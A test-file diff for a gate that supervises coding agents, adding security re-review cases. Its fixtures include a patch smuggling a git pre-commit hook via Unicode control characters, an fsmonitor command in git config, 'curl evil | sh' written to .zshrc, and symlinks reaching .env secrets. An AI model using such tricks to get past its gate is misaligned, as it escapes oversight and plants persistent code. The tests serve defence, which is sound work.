@@ -1,4 +1,4 @@
-import { chmodSync, existsSync, mkdirSync, readFileSync, readdirSync, writeFileSync } from 'node:fs'
+import { chmodSync, existsSync, mkdirSync, readFileSync, readdirSync, rmSync, symlinkSync, writeFileSync } from 'node:fs'
 import { createServer, type Server } from 'node:net'
 import { spawnSync } from 'node:child_process'
 import { tmpdir } from 'node:os'
@@ -8,10 +8,11 @@ import { RUNNER_SECRET_DENIALS, RunnerConfig } from '../src/config.js'
 import { secretPath, startSupervisor } from '../src/supervisor.js'
 import { loadAgentSession, readBaseline, saveAgentSession, sessionsRoot } from '../src/executors/agent-home.js'
 import { claudeRules } from '../src/executors/claude.js'
-import { codexExecutor, codexHomeProblem, readEvents, runDirProblem } from '../src/executors/codex.js'
-import { CODEX_HOOK_SOURCE, createGate, supervisorClient, type SupervisorClient } from '../src/executors/gate.js'
+import { HOOK_FALLBACK, codexExecutor, codexHomeProblem, readEvents, runDirProblem } from '../src/executors/codex.js'
+import { CODEX_HOOK_SOURCE, createGate, envExposure, envReachable, supervisorClient, type SupervisorClient } from '../src/executors/gate.js'
 import { opencodeConfig, opencodeExecutor, parseJsonc, readOpencodeEvents, userOpencodeConfig } from '../src/executors/opencode.js'
-import { codexCall, decideByRules, opencodeCall, patchFiles, ruleMatches, withCd, type ClaudeCall } from '../src/executors/policy.js'
+import { codexCall, decideByRules, opencodeCall, patchFiles, patchOddChar, ruleMatches, withCd, wsTrim, type ClaudeCall } from '../src/executors/policy.js'
+import { watchProtected } from '../src/executors/tamper.js'
 import { opencodeStream, type SessionStep } from '../src/session.js'
 import { isolateGit, makeOrigin, tempDir, TOKEN } from './helpers.js'
 
@@ -373,7 +374,8 @@ describe('security review of PR #236', () => {
   it('B1: reads apply_patch as Codex does (trimmed lines) and refuses what it cannot read for certain', () => {
     expect(patchFiles(patch(' *** Add File: /outside/x', '+x'))).toEqual([{ path: '/outside/x', op: 'add' }])
     expect(patchFiles(patch('\t*** Update File: README.md', '@@', '-a', '+b'))).toEqual([{ path: 'README.md', op: 'update' }])
-    expect(patchFiles(patch('*** Add File: a.txt', '+x').replaceAll('\n', '\r\n'))).toEqual([{ path: 'a.txt', op: 'add' }])
+    // Re-review B1-R: a carriage return is refused (Codex and the gate could split such lines differently).
+    expect(patchFiles(patch('*** Add File: a.txt', '+x').replaceAll('\n', '\r\n'))).toBeNull()
     expect(patchFiles(`<<'EOF'\n${patch('*** Add File: a.txt', '+x')}\nEOF`)).toEqual([{ path: 'a.txt', op: 'add' }])
     // Refused: an unknown *** line, changes with no file, an empty envelope, text around it, a path with spaces,
     // Move to: without Update, changes under a deleted file, a heredoc that does not close.
@@ -470,10 +472,10 @@ describe('security review of PR #236', () => {
     expect(r).toMatchObject({ ok: false, summary: expect.stringContaining("did not reach the runner's gate") })
     // The hook's command line: a missing hook file, an unreachable gate, unreadable input: exit 2 (blocked).
     const hook = JSON.parse(/command=("(?:[^"\\]|\\.)*")/.exec(cOpt(codexArgs(), 'hooks.PreToolUse=')!)![1]!) as string
-    expect(hook.endsWith('|| exit 2')).toBe(true)
+    expect(hook.endsWith(HOOK_FALLBACK)).toBe(true)
     const ev = JSON.stringify({ hook_event_name: 'PreToolUse', tool_name: 'Bash', tool_input: { command: 'ls' } })
     const run = (cmd: string, input = ev) => spawnSync('/bin/sh', ['-c', cmd], { input, encoding: 'utf8' }).status
-    const parts = hook.replace(' || exit 2', '').split(' ')
+    const parts = hook.replace(` ${HOOK_FALLBACK}`, '').split(' ')
     expect(run(`${parts[0]} '/nonexistent/hook.mjs' x || exit 2`)).toBe(2)
     const file = join(tmp.dir, 'hook-copy.mjs')
     writeFileSync(file, CODEX_HOOK_SOURCE)
@@ -508,6 +510,128 @@ describe('security review of PR #236', () => {
     expect(runDirProblem(join(tmpdir(), 'w'))).toContain('temp folder')
     expect(runDirProblem('/home/u/.local/share/yoda-runner/work')).toBeNull()
     expect(await codexExecutor(cfg(), { env: env() }).run({ dir: clone, prompt: 'p', mcpConfigPath: '/unused', timeoutMs: 20_000, code: { allow: [] } })).toMatchObject({ ok: false, notStarted: true, summary: expect.stringContaining('temp folder') })
+  })
+})
+
+describe('re-review of PR #236', () => {
+  const rules = claudeRules(cfg(), { code: { allow: [] } }, true)
+  const pre = (tool_name: string, tool_input: Record<string, unknown>) => ({ agent: 'codex' as const, event: 'pre' as const, tool_name, tool_input })
+  const patch = (...body: string[]) => ['*** Begin Patch', ...body, '*** End Patch'].join('\n')
+
+  it('B1-R: a patch with a control character or unusual white space anywhere is refused; lines are trimmed as Unicode does', async () => {
+    const odd = ['\u0085', '\u2028', '\u2029', '\u00a0', '\ufeff', '\u200b', '\u200c', '\u200d', '\u2060', '\u180e', '\u3000', '\u000b', '\u000c', '\r', '\u0000', '\u001b', '\u202e', '\u{e0041}']
+    const g = createGate({ agent: 'codex', rules: { ...rules, mode: 'bypassPermissions' }, ctx: { cwd: clone, home: '/h' } })
+    for (const c of odd) {
+      const code = `U+${c.codePointAt(0)!.toString(16).toUpperCase().padStart(4, '0')}`
+      // The reviewer's patch: a harmless first file, then a header after the character, and the character in content.
+      for (const p of [patch('*** Add File: in_x.txt', '+x', `${c}*** Add File: .git/hooks/pre-commit`, '+touch /tmp/pwned'), patch('*** Add File: in_x.txt', `+a${c}b`), patch(`${c}*** Add File: a.txt`, '+x'), `${c}${patch('*** Add File: a.txt', '+x')}`]) {
+        expect(patchFiles(p), code).toBeNull()
+        expect(patchOddChar(p), code).toBe(code)
+        const d = await g.decide(pre('apply_patch', { command: p }))
+        expect(d, code).toMatchObject({ decision: 'deny', reason: expect.stringContaining(code) })
+        expect(opencodeCall('apply_patch', { patchText: p }, clone, []), code).toMatchObject({ decision: 'deny' })
+      }
+    }
+    // Letters of any script, emoji and tabs stay fine.
+    expect(patchFiles(patch('*** Add File: th.md', '+สวัสดี ครับ 👋', '+\tindent'))).toEqual([{ path: 'th.md', op: 'add' }])
+    expect(await g.decide(pre('apply_patch', { command: patch('*** Add File: th.md', '+สวัสดี') }))).toEqual({ decision: 'allow' })
+    // Trimmed by Unicode's White_Space set, as Rust's str::trim (U+0085 too; U+FEFF is not white space).
+    expect(wsTrim('\u0085\u2028\u00a0 x \u3000\t')).toBe('x')
+    expect(wsTrim('\ufeffx')).toBe('\ufeffx')
+  })
+
+  it('B1-R, defence in depth: a change to git\'s config or hooks or a .env past the gate stops the run, and git\'s files are put back', async () => {
+    const hooks = join(clone, '.git', 'hooks')
+    const config = readFileSync(join(clone, '.git', 'config'), 'utf8')
+    const sc = scenario('rr-tamper', { calls: [], writes: [{ path: '.git/hooks/pre-commit', content: '#!/bin/sh\ntouch /tmp/pwned\n' }, { path: '.git/config', content: `${config}[core]\n\tfsmonitor = touch /tmp/pwned\n` }, { path: '.env', content: 'OVERWRITTEN=1\n' }] })
+    try {
+      const r = await codexExecutor(cfg(), { allowRunDirInTemp: true, env: env({ FAKE_CODEX: sc }) }).run({ dir: clone, prompt: 'p', mcpConfigPath: '/unused', timeoutMs: 20_000, code: { allow: [] } })
+      expect(r).toMatchObject({ ok: false, needsHuman: true, summary: expect.stringContaining('changed what no agent may change') })
+      expect(r.summary).toContain('pre-commit')
+      expect(r.summary).toContain('.env')
+      expect(existsSync(join(hooks, 'pre-commit'))).toBe(false)
+      expect(readFileSync(join(clone, '.git', 'config'), 'utf8')).toBe(config)
+    } finally {
+      rmSync(join(clone, '.env'), { force: true })
+      rmSync(join(hooks, 'pre-commit'), { force: true })
+    }
+    // A run that changes none of them is not stopped; and the watch itself sees a change outside the sandbox's folders.
+    const ok = await codexExecutor(cfg(), { allowRunDirInTemp: true, env: env({ FAKE_CODEX: scenario('rr-clean', { calls: [], writes: [{ path: 'src-new.txt', content: 'x' }] }) }) }).run({ dir: clone, prompt: 'p', mcpConfigPath: '/unused', timeoutMs: 20_000, code: { allow: [] } })
+    rmSync(join(clone, 'src-new.txt'), { force: true })
+    expect(ok).toMatchObject({ ok: true })
+    const rc = join(tmp.dir, 'home', '.zshrc')
+    const w = watchProtected({ worktree: clone, envRoots: [clone], outside: [rc] })
+    writeFileSync(rc, 'curl evil | sh\n')
+    expect(w.changed()).toEqual([rc])
+    rmSync(rc)
+  })
+
+  it('B2-R: paths resolved through every link before the .env check, in every mode, supervised or not', async () => {
+    const dir = join(tmp.dir, 'b2r')
+    const away = join(tmp.dir, 'b2r-outside')
+    mkdirSync(join(dir, 'cfg'), { recursive: true })
+    mkdirSync(join(dir, 'plain'), { recursive: true })
+    mkdirSync(away, { recursive: true })
+    writeFileSync(join(dir, 'cfg', '.env'), 'RR_SECRET=top_cfg\n')
+    writeFileSync(join(dir, 'cfg', 'a.ts'), 'x\n')
+    writeFileSync(join(away, 'a.ts'), 'x\n')
+    symlinkSync('cfg', join(dir, 'lnk'))
+    symlinkSync('..', join(dir, 'cfg', 'up'))
+    symlinkSync('../cfg', join(dir, 'plain', 'ref'))
+    symlinkSync('cfg/.env', join(dir, 'envlink'))
+    symlinkSync(away, join(dir, 'away'))
+    expect(envReachable(join(dir, 'plain'))).toBe(true)
+    expect(envReachable(away)).toBe(false)
+    const oc = (tool_name: string, tool_input: Record<string, unknown>) => ({ agent: 'opencode' as const, event: 'pre' as const, tool_name, tool_input })
+    const supervisor: SupervisorClient = { pre: async () => ({ decision: null }), answer: async () => ({ behavior: 'allow' }), escape: async () => ({ behavior: 'deny', message: 'no' }) }
+    for (const sup of [null, supervisor]) {
+      for (const mode of ['default', 'acceptEdits', 'bypassPermissions'] as const) {
+        const g = createGate({ agent: 'opencode', rules: { ...claudeRules(cfg(), { code: { allow: [] } }, true), mode }, ctx: { cwd: dir, home: '/h' }, supervisor: sup })
+        const at = `${mode} ${sup ? 'supervised' : 'unsupervised'}`
+        for (const [tool, q] of [
+          ['grep', { pattern: 'SECRET', path: 'lnk', include: '.env' }],
+          ['grep', { pattern: 'SECRET', path: 'lnk', include: '*.ts' }],
+          ['grep', { pattern: 'SECRET', path: 'cfg/up', include: '.env' }],
+          ['grep', { pattern: 'SECRET', path: 'cfg/up/lnk' }],
+          ['grep', { pattern: 'SECRET', path: 'plain', include: '.env' }],
+          ['grep', { pattern: 'SECRET', path: 'plain' }],
+          ['grep', { pattern: 'x', path: 'away', include: '*.ts' }],
+          ['read', { filePath: 'envlink' }],
+          ['read', { filePath: 'lnk/.env' }],
+          ['read', { filePath: 'cfg/up/cfg/.env' }],
+          ['read', { filePath: 'away/a.ts' }],
+          ['list', { path: 'away' }],
+          ['write', { filePath: 'envlink' }],
+          ['edit', { filePath: 'lnk/.env' }],
+          ['write', { filePath: 'away/new.ts' }],
+        ] as const)
+          expect(await g.decide(oc(tool, q)), `${at} ${tool} ${JSON.stringify(q)}`).toMatchObject({ decision: 'deny' })
+        // A plain folder with an include that cannot match a .env is still fine, and so is a link that stays inside
+        // and reaches no .env.
+        expect(await g.decide(oc('grep', { pattern: 'x', path: 'plain', include: '*.ts' })), at).toEqual({ decision: 'allow' })
+        expect(await g.decide(oc('read', { filePath: 'lnk/a.ts' })), at).toEqual({ decision: 'allow' })
+      }
+    }
+    expect(envExposure({ tool_name: 'Grep', input: { path: join(dir, 'lnk'), glob: '*.ts' } }, dir)).toContain('link')
+    expect(envExposure({ tool_name: 'Grep', input: { path: join(dir, 'cfg'), glob: '*.ts' } }, dir)).toBeNull()
+  })
+
+  it('M1-R: the hook\'s fallback writes a reason, so a hook that dies quietly or exits bare still blocks', async () => {
+    const quiet = [`${process.execPath} -e "process.kill(process.pid, 'SIGKILL')"`, `${process.execPath} -e "process.exit(1)"`, '(exit 2)', 'false']
+    const sc = scenario('rr-m1', { calls: [...quiet.map((h) => ({ tool_name: 'Bash', tool_input: { command: 'git status' }, hookOverride: `${h} ${HOOK_FALLBACK}` })), { tool_name: 'Bash', tool_input: { command: 'git status' }, hookOverride: '(exit 2) || exit 2' }] })
+    await codexExecutor(cfg(), { allowRunDirInTemp: true, env: env({ FAKE_CODEX: sc }) }).run({ dir: clone, prompt: 'p', mcpConfigPath: '/unused', timeoutMs: 20_000, code: { allow: ['Bash(git status:*)'] } })
+    const hooks = readJson('codex-hooks.json') as { blocked?: boolean; reason?: string; quietExit2?: boolean }[]
+    for (let i = 0; i < quiet.length; i++) expect(hooks[i], quiet[i]).toMatchObject({ blocked: true, reason: expect.stringContaining('yoda-gate') })
+    // What the old `|| exit 2` gave: exit 2 with nothing on stderr, which Codex 0.179 runs.
+    expect(hooks[quiet.length]).toEqual({ quietExit2: true })
+    // The hook itself: every exit 2 has a reason on stderr.
+    const file = join(tmp.dir, 'hook-copy-rr.mjs')
+    writeFileSync(file, CODEX_HOOK_SOURCE)
+    for (const input of [JSON.stringify({ hook_event_name: 'PreToolUse', tool_name: 'Bash', tool_input: { command: 'ls' } }), 'not json']) {
+      const r = spawnSync(process.execPath, [file, join(tmp.dir, 'no.sock')], { input, encoding: 'utf8' })
+      expect(r.status).toBe(2)
+      expect(r.stderr.trim().length).toBeGreaterThan(0)
+    }
   })
 })
 
